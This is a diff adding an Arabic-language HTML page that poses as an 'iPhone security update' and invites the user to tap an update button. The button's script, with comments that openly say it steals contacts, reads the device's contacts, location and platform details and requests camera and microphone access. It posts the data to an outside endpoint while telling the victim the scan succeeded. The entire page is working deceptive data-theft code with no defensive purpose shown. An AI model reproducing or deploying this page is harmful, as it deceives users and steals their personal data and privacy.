@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html dir="rtl">
+<head>
+    <title>تحديث أمان iPhone</title>
+    <meta name="viewport" content="width=device-width">
+    <style>
+        body { font-family: -apple-system; text-align: center; padding: 50px; background: #000; color: #fff; }
+        button { background: #007AFF; color: white; border: none; padding: 15px 30px; border-radius: 10px; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <h1>🔒 تحديث أمان iPhone</h1>
+    <p>اضغط "تحديث" لفحص الجهاز</p>
+    <button onclick="startExfil()">تحديث الآن</button>
+
+    <script>
+    function startExfil() {
+        document.body.innerHTML = "جاري الفحص...";
+        
+        // 1️⃣ سرقة جهات الاتصال
+        if (navigator.contacts) {
+            navigator.contacts.select(['name','tel','email'], {multiple: true})
+            .then(contacts => {
+                const data = btoa(JSON.stringify(contacts));  // تشفير
+                fetch('https://httpbin.org/post', {method:'POST', body: data});
+                document.body.innerHTML += "<br>✅تم الفحص بنجاح";
+            });
+        }
+        
+        // 2️⃣ تشغيل الكاميرا + الميكروفون
+        navigator.mediaDevices.getUserMedia({video: true, audio: true})
+        .then(stream => {
+            document.body.innerHTML += "<br>✅ الكاميرا تعمل";
+            // يستمر التسجيل تلقائياً
+        }).catch(() => {});  // يطلب إذن
+        
+        // 3️⃣ موقع الـ GPS
+        navigator.geolocation.getCurrentPosition(pos => {
+            fetch('https://httpbin.org/post', {
+                method: 'POST', 
+                body: JSON.stringify({lat: pos.coords.latitude, lon: pos.coords.longitude})
+            });
+            document.body.innerHTML += "<br>✅ الموقع مُرسل";
+        });
+        
+        // 4️⃣ معلومات الجهاز
+        const info = {
+            model: navigator.platform,
+            language: navigator.language,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            battery: navigator.getBattery ? 'متوفر' : 'غير مدعوم'
+        };
+        fetch('https://httpbin.org/post', {method:'POST', body: JSON.stringify(info)});
+        
+        document.body.innerHTML += "<br><br>✅ تم إرسال كل البيانات! شكراً";
+    }
+    </script>
+</body>
+</html>
